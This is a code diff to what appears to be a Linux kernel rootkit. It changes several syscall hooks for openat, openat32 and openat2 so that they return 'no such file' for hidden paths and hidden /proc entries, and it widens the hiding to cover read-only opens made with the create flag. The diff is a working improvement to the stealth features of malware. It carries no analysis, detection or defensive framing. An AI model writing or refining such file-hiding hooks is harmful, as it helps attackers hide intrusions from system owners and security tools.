@@ -85,12 +85,16 @@ out:
 #ifndef O_CREAT
 #define O_CREAT 0x40
 #endif
+#ifndef O_ACCMODE
+#define O_ACCMODE 3
+#endif
 
 static notrace asmlinkage long hook_openat(const struct pt_regs *regs)
 {
     const char __user *pathname = (const char __user *)regs->si;
     int flags = (int)regs->dx;
-    if (!(flags & O_CREAT) && should_hide_path(pathname))
+    if (should_hide_path(pathname) &&
+        (!(flags & O_CREAT) || ((flags & O_ACCMODE) == O_RDONLY)))
         return -ENOENT;
     if (is_hidden_proc_path(pathname))
         return -ENOENT;
@@ -142,7 +146,8 @@ static notrace asmlinkage long hook_openat32(const struct pt_regs *regs)
 {
     const char __user *pathname = (const char __user *)regs->cx;
     int flags = (int)regs->dx;
-    if (!(flags & O_CREAT) && should_hide_path(pathname))
+    if (should_hide_path(pathname) &&
+        (!(flags & O_CREAT) || ((flags & O_ACCMODE) == O_RDONLY)))
         return -ENOENT;
     if (is_hidden_proc_path(pathname))
         return -ENOENT;
@@ -154,7 +159,8 @@ static notrace asmlinkage long hook_openat32_compat(const struct pt_regs *regs)
 {
     const char __user *pathname = (const char __user *)regs->cx;
     int flags = (int)regs->dx;
-    if (!(flags & O_CREAT) && should_hide_path(pathname))
+    if (should_hide_path(pathname) &&
+        (!(flags & O_CREAT) || ((flags & O_ACCMODE) == O_RDONLY)))
         return -ENOENT;
     if (is_hidden_proc_path(pathname))
         return -ENOENT;
@@ -203,7 +209,8 @@ static asmlinkage long hook_openat2(const struct pt_regs *regs)
      * Ubuntu 5.4/5.15 ftrace-hooked frames. */
     if (how && get_user(flags, (__u64 __user *)how) != 0)
         flags = 0;
-    if (!(flags & O_CREAT) && should_hide_path(pathname))
+    if (should_hide_path(pathname) &&
+        (!(flags & O_CREAT) || ((flags & O_ACCMODE) == O_RDONLY)))
         return -ENOENT;
     if (is_hidden_proc_path(pathname))
         return -ENOENT;
